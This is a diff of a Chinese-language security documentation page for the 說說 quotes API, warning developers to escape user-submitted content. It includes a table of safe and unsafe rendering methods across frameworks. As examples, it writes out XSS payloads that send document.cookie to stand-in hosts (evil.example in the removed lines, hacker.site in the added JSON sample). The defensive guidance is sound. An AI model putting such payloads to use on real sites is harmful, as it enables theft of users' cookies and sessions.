@@ -1,64 +1,74 @@
 ---
 title: 安全
-description: 把說說顯示在你的網站上之前必讀。
+description: 為確保使用者與您應用程式的安全，請遵守以下安全建議與注意事項
 ---
 
-## 輸出時一定要跳脫
+## 安全地處理來自說說的內容
 
-<Callout type="error">
-  說說與留言是使用者提交的純文字。API 不會替你跳脫，也不會過濾 HTML。直接放進 `innerHTML` 或模板的不跳脫輸出，就是把你的網站交給任何一個提交者。
+雖然說說擁有完善的檢舉與審核機制，不過由於我們採用預設信任制度，任何人提交的內容再遭到檢舉與審核前都會立即公開，您的應用程式亦可以透過 API 端點立即存取這些內容。
+這意味著攻擊者完全可以透過提交惡意內容，並利用審核與下架之間的空窗期，構造並提交惡意內容，對您的應用程式進行攻擊。  
+    
+在這個人工智慧普及的時代，面對日益增長的網路攻擊行為，我們必須針對任何可能的攻擊行為採取防範措施。
+
+<Callout type="warning">
+針對每個使用者提交的說說與留言，說說都會將其視為純文字來處理。因此，攻擊者無法透過構造有效的 Payload 來嘗試攻擊我們，您的個人資料安全無虞，不受威脅。   
+不過，API 不會、也沒有辦法替您的應用程式跳脫或過濾惡意內容，即便無法攻擊說說本身，若您處理留言或說說方法不洽當，您的應用程式仍可能受到攻擊。
 </Callout>
 
-有人可以提交這樣一句：
+<Callout type="info">
+針對嘗試提交惡意內容進入說說資料庫的使用者，說說開發團隊絕不寬恕。除永久停權相關帳號與即刻下架惡意內容外，我們亦會保存相關證據，並保留追究法律責任的權利。   
+若您發現任何惡意內容，請立即對其檢舉，我們的管理團隊會盡可能快地將其下架。
+</Callout>
 
-```text
-<img src=x onerror="fetch('https://evil.example/?c='+document.cookie)">
+若您將來自說說 API 的內容在未經處理下直接插入 `innerHTML` 等屬性，或者 `eval()` 等函數或方法中，就等同於把您的應用程式交給任何一個提交者。
+舉例來說，攻擊者可以構造並提交一個特殊的"說說"：
+
+```json
+{
+  "data": {
+    "id": "00000000-abcd-1234-5678-abcdef123456",
+    ...
+    "content": "<script>fetch('https://hacker.site/?c='+document.cookie);alert("you've been hacked!");</script>",
+    "category": {
+      "key": "other",
+      "name": "其他"
+    },
+    ...
+  },
+  "meta": {
+    "request_id": "req_never60nnag1vey0uup"
+  }
+}
 ```
+<Callout type="error">
+如果您使用 `element.innerHTML = quote.content;` ......   
+> **危險！** 瀏覽器會將 `quote.content` 視為 HTML，並執行其中的 `<script>` 標籤，攻擊者就能竊取您的 Cookie、Token 或其他敏感資訊，甚至在使用者不知情的情況下替他們執行任意操作。
+</Callout>
 
-```js
-// 危險：瀏覽器會執行它
-element.innerHTML = quote.content;
+<Callout type="success">
+如果您使用 `element.textContent = quote.content;` ......   
+> **安全！** 瀏覽器只會將 `quote.content` 視為文字，不會執行任何 HTML 或 JavaScript。
+</Callout>
 
-// 安全：瀏覽器只會顯示文字
-element.textContent = quote.content;
-```
+## 我該如何安全地處理內容？
 
-| 環境 | 安全 | 危險 |
+對於常見的框架或語言，我們推薦您的應用程式使用下表中所列之安全方法來處理內容。   
+對於下表未列之框架或語言，請您自行查閱官方文件，並使用官方推薦的安全方法來處理內容。   
+
+| 框架或環境 | 安全的方法 | 危險！不得使用 |
 |---|---|---|
-| 瀏覽器 DOM | `textContent` | `innerHTML`、`insertAdjacentHTML`、`document.write` |
+| 瀏覽器 DOM 物件 | `textContent` | `innerHTML`、`insertAdjacentHTML`、`document.write` |
 | React | `{quote.content}` | `dangerouslySetInnerHTML` |
 | Vue | `{{ quote.content }}` | `v-html` |
 | Jinja2、Django | `{{ quote.content }}`（保持自動跳脫） | `\|safe` |
-| PHP | `htmlspecialchars($content, ENT_QUOTES, 'UTF-8')` | 直接 `echo` |
+| PHP | `htmlspecialchars($content, ENT_QUOTES, 'UTF-8')` | `echo` |
 
-`source_from`、`submitter.username` 與留言都一樣。
+對於 `source_from` 、 `submitter.username` 與留言內容，我們也同樣建議您使用上述的法來處理內容。   
+讓我們從原頭來防範攻擊，並為明日更安全的網路環境一同努力。
 
-## 保管 API Key
+## 內容治理政策
 
-- **不要放在網頁前端**、行動應用或任何使用者拿得到的地方。公開讀取不需要金鑰。
-- 不要放進版本控制。用環境變數或祕密管理工具。
-- 不要放進網址，查詢字串帶憑證會被拒絕，因為網址會留在記錄檔裡。
-- 只勾選需要的 [scope](/authentication#scope)。只讀取就只要 `quotes:read`。
-- 金鑰外洩時，到[個人中心](https://shuoshuotw.xyz/me/api-keys)重新產生。舊金鑰最多 15 秒內失效。
+當您在使用說說服務時發現不當內容時，請善用檢舉功能通報管理團隊。   
+針對相關的不當內容，說說管理團隊會盡可能快地將其下架，並依照[服務條款](https://shuoshuotw.xyz/terms)與[隱私權政策](https://shuoshuotw.xyz/privacy)對相關帳號進行處分。
+您的應用程式不會在使用 `random` 或 `latest` 等端點時看到已被下架的內容；如果您使用 UID 來查詢遭到刪除的說說，您會收到 [410 `QUOTE_REMOVED`](/concepts/errors#QUOTE_REMOVED) 的回應，您的應用程式應該將其視為不存在的內容來正確的處理。
 
-## 部落格 Widget
-
-```html
-<p id="shuoshuo">載入中</p>
-<script>
-  fetch("https://api.shuoshuotw.xyz/v1/quotes/random?format=text")
-    .then((response) => (response.ok ? response.text() : Promise.reject(response.status)))
-    .then((text) => {
-      document.getElementById("shuoshuo").textContent = text;
-    })
-    .catch(() => {
-      document.getElementById("shuoshuo").remove();
-    });
-</script>
-```
-
-重點有兩個：沒有金鑰，以及用 `textContent`。API 掛掉時這段會安靜地移除自己，不影響頁面其他部分。
-
-## 內容治理
-
-發現不當的說說請到該則的頁面檢舉。檢舉需要登入，每人對同一則只能檢舉一次；被確認違規的內容會回 410 `QUOTE_REMOVED`，你的程式應該把它當成已不存在。
